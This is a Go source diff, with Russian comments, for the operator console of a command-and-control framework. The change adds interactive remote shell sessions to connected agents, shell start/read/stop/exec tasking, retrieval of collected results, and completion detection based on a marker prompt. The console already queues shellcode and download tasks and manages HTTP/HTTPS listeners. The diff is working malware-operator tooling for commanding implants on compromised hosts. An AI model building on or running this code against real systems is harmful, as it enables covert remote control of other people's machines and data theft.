@@ -27,6 +27,10 @@ type console struct {
 	histIdx int
 	line    []rune
 	cursor  int
+
+	shellAgentID string // непустой — активная интерактивная shell-сессия
+	shellWaiting bool   // ждём завершения текущей команды (ввод заблокирован)
+	shellTail    string // хвост накопленного вывода для детекта маркер-промпта
 }
 
 func newConsole() *console {
@@ -34,6 +38,9 @@ func newConsole() *console {
 }
 
 func (c *console) promptStr() string {
+	if c.shellAgentID != "" {
+		return colMagenta + "shell " + shortID(c.shellAgentID) + "> " + colReset
+	}
 	return colGreen + colBold + "C2> " + colReset
 }
 
@@ -224,6 +231,10 @@ func (c *console) execute(args []string) bool {
 		c.printAgents()
 	case "task":
 		c.taskCmd(args)
+	case "shell":
+		c.shellCmd(args)
+	case "results":
+		c.resultsCmd(args)
 	case "clearDB":
 		if err := db.ClearAll(); err != nil {
 			c.Error("error: " + err.Error())
@@ -257,10 +268,13 @@ func (c *console) printHelp() {
 	b.WriteString(colBold + colCyan + "commands" + colReset + "\n")
 	b.WriteString(line("help", "show this help"))
 	b.WriteString(line("list", "list all agents"))
-	b.WriteString(line("task <id> shell <command>", "queue a shell command"))
+	b.WriteString(line("shell <id>", "interactive shell session (over HTTPS)"))
+	b.WriteString(line("task <id> shell start|read|stop", "shell lifecycle"))
+	b.WriteString(line("task <id> shell exec <command>", "run a command in the shell"))
 	b.WriteString(line("task <id> shellcode <file>", "queue a shellcode file"))
 	b.WriteString(line("task <id> url <image_url>", "queue an image-url download"))
 	b.WriteString(line("task <id> exit", "queue an exit task"))
+	b.WriteString(line("results <id>", "show collected results"))
 	b.WriteString(line("listener create <name> <host> <port> <http|https> [cert] [key]", "create listener"))
 	b.WriteString(line("listener start|stop|delete <id>", "manage listeners"))
 	b.WriteString(line("listener list", "list listeners"))
@@ -320,7 +334,7 @@ func (c *console) printAgents() {
 
 func (c *console) taskCmd(args []string) {
 	if len(args) < 3 {
-		c.Error("usage: task <agent_id> shell <command> | shellcode <file> | url <image_url> | exit")
+		c.Error("usage: task <agent_id> shell start|read|stop|exec <cmd> | shellcode <file> | url <image_url> | exit")
 		return
 	}
 	agentID, ok := resolveAgentID(args[1])
@@ -332,15 +346,39 @@ func (c *console) taskCmd(args []string) {
 	switch args[2] {
 	case "shell":
 		if len(args) < 4 {
-			c.Error("usage: task <agent_id> shell <command>")
+			c.Error("usage: task <agent_id> shell start|read|stop|exec <command>")
 			return
 		}
-		cmd := strings.Join(args[3:], " ")
-		if err := tasks.TaskAdd(agentID, map[string]any{"shell": cmd}); err != nil {
-			c.Error("failed to queue task: " + err.Error())
-			return
+		action := args[3]
+		switch action {
+		case "start", "read", "stop":
+			if err := tasks.TaskAdd(agentID, map[string]any{"shell": map[string]any{"action": action}}); err != nil {
+				c.Error("failed to queue task: " + err.Error())
+				return
+			}
+			c.Success("shell " + action + " queued for " + shortID(agentID))
+
+		case "exec":
+			if len(args) < 5 {
+				c.Error("usage: task <agent_id> shell exec <command>")
+				return
+			}
+			cmd := strings.Join(args[4:], " ")
+			if err := tasks.TaskAdd(agentID, map[string]any{"shell": map[string]any{"action": "exec", "data": cmd}}); err != nil {
+				c.Error("failed to queue task: " + err.Error())
+				return
+			}
+			c.Success("shell exec queued for " + shortID(agentID))
+
+		default:
+			// обратная совместимость: task <id> shell <command> = exec
+			cmd := strings.Join(args[3:], " ")
+			if err := tasks.TaskAdd(agentID, map[string]any{"shell": map[string]any{"action": "exec", "data": cmd}}); err != nil {
+				c.Error("failed to queue task: " + err.Error())
+				return
+			}
+			c.Success("shell exec queued for " + shortID(agentID))
 		}
-		c.Success("shell task queued for " + shortID(agentID))
 
 	case "shellcode":
 		if len(args) < 4 {
@@ -376,6 +414,81 @@ func (c *console) taskCmd(args []string) {
 	default:
 		c.Error("unknown task type: " + args[2])
 	}
+}
+
+func (c *console) resultsCmd(args []string) {
+	if len(args) < 2 {
+		c.Error("usage: results <agent_id>")
+		return
+	}
+	agentID, ok := resolveAgentID(args[1])
+	if !ok {
+		c.Error("agent not found: " + args[1])
+		return
+	}
+	results, err := db.ResultList(agentID)
+	if err != nil {
+		c.Error("error: " + err.Error())
+		return
+	}
+	if len(results) == 0 {
+		c.Info("no results for " + shortID(agentID))
+		return
+	}
+	var b strings.Builder
+	for _, r := range results {
+		b.WriteString(r.Output)
+		if !strings.HasSuffix(r.Output, "\n") {
+			b.WriteString("\n")
+		}
+	}
+	c.out(b.String())
+}
+
+// shellCmd запускает интерактивную shell-сессию для агента.
+func (c *console) shellCmd(args []string) {
+	if len(args) < 2 {
+		c.Error("usage: shell <agent_id>")
+		return
+	}
+	agentID, ok := resolveAgentID(args[1])
+	if !ok {
+		c.Error("agent not found: " + args[1])
+		return
+	}
+	if c.shellAgentID != "" {
+		c.Error("already in a shell session — type 'exit' first")
+		return
+	}
+	if err := tasks.TaskAdd(agentID, map[string]any{"shell": map[string]any{"action": "start"}}); err != nil {
+		c.Error("failed to queue start: " + err.Error())
+		return
+	}
+	c.shellAgentID = agentID
+	c.Info("interactive shell started for " + shortID(agentID) + " (type 'exit' to leave)")
+}
+
+// shellInput обрабатывает строку, введённую в режиме shell-сессии.
+func (c *console) shellInput(line string) {
+	if line == "exit" || line == "quit" {
+		_ = tasks.TaskAdd(c.shellAgentID, map[string]any{"shell": map[string]any{"action": "stop"}})
+		c.shellAgentID = ""
+		c.shellWaiting = false
+		c.shellTail = ""
+		c.Info("shell session closed")
+		return
+	}
+	if c.shellWaiting {
+		c.Info("waiting for the previous command to finish...")
+		return
+	}
+	if err := tasks.TaskAdd(c.shellAgentID, map[string]any{"shell": map[string]any{"action": "exec", "data": line}}); err != nil {
+		c.Error("failed to queue command: " + err.Error())
+		return
+	}
+	c.shellWaiting = true
+	c.shellTail = ""
+	// вывод приходит через события notify.Result
 }
 
 func (c *console) listenerCmd(args []string) {
@@ -522,6 +635,22 @@ func (c *console) handleEvent(ev notify.Event) {
 	switch ev.Type {
 	case "new_agent":
 		c.notifyNewAgent(ev)
+	case "result":
+		if c.shellAgentID != "" && ev.AgentID == c.shellAgentID {
+			// в shell-сессии — вывод как есть
+			c.out(ev.Output)
+			// детектим маркер-промпт -> команда завершена, разблокируем ввод
+			c.shellTail += ev.Output
+			if len(c.shellTail) > 16 {
+				c.shellTail = c.shellTail[len(c.shellTail)-16:]
+			}
+			if strings.HasSuffix(strings.TrimRight(c.shellTail, "\r\n"), "__EOL__>") {
+				c.shellWaiting = false
+			}
+		} else {
+			// обычный результат — с префиксом
+			c.out(colBlue + "[result] " + shortID(ev.AgentID) + ":" + colReset + "\n" + ev.Output)
+		}
 	}
 }
 
@@ -695,6 +824,10 @@ func GetConsole() {
 			input = strings.TrimSpace(input)
 			if input == "" {
 				c.renderPrompt()
+				continue
+			}
+			if c.shellAgentID != "" {
+				c.shellInput(input)
 				continue
 			}
 			args := strings.Fields(input)
